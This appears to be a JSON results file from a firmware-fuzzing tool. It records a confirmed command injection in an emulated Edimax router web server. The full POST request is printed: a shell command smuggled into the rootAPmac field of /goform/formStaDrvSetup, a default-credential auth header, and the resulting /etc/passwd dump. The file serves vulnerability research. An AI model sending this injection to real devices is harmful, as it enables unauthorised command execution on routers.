@@ -1,0 +1,101 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": 0,
+    "signal": "",
+    "elapsed": 0.7,
+    "resp": "HTTP/1.0 302 Redirect\r\nDate: Sat, 19 Dec 2026 12:33:43 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: /index1.asp\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/index1.asp\">location</a>.\r\n\t\tPlease upd",
+    "resp_len": 367,
+    "runtime": "chroot+qemu-mipsel",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "formStaDrvSetup",
+      "address": "0x4914e8",
+      "endpoint": "/goform/formStaDrvSetup",
+      "source": "websGetVar",
+      "source_param": "rootAPmac",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "cmd",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "formStaDrvSetup",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "rootAPmac",
+            "value": "00:11:22:33:44:55'$(cp /etc/passwd /tmp/fwmap_mango_proof)'",
+            "path": "/goform/formStaDrvSetup",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "97",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "rootAPmac=00%3A11%3A22%3A33%3A44%3A55%27%24%28cp+%2Fetc%2Fpasswd+%2Ftmp%2Ffwmap_mango_proof%29%27",
+            "channel": "form",
+            "desc": "rootAPmac 塞 59 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 850998788.8,
+            "resp": "HTTP/1.0 200 OK\nServer: Boa/0.94.14rc21\r\nPragma: no-cache\nCache-control: no-cache\nContent-Type: text/html\n\n<html>\n<body class=\"background\" onLoad=document.location.replace(\"\")></html>\n",
+            "resp_len": 184,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "",
+            "effect": "root:x:0:0:root:/root:/bin/sh\ndnrd:x:1:1:dnrd:/:/bin/sh\nbin:x:1:1:bin:/bin:\ndaemon:x:2:2:daemon:/sbin:\nadm:x:3:4:adm:/var/adm:\nlp:x:4:7:lp:/var/spool/lpd:\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/spool/mail:\nn"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "mipsel",
+    "runtime": "chroot+qemu-mipsel",
+    "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs",
+    "binary_sha256": "8dccd5230765576d34a3b79fcf2d5955e732892a78b3e016c4f4ca79c3a09958",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "cp /etc/passwd /tmp/fwmap_mango_proof",
+    "check": "/tmp/fwmap_mango_proof",
+    "one_shot": true,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/cross-fw/edimax/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null
+  },
+  "generated_at": 1797683589.263585,
+  "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs"
+}
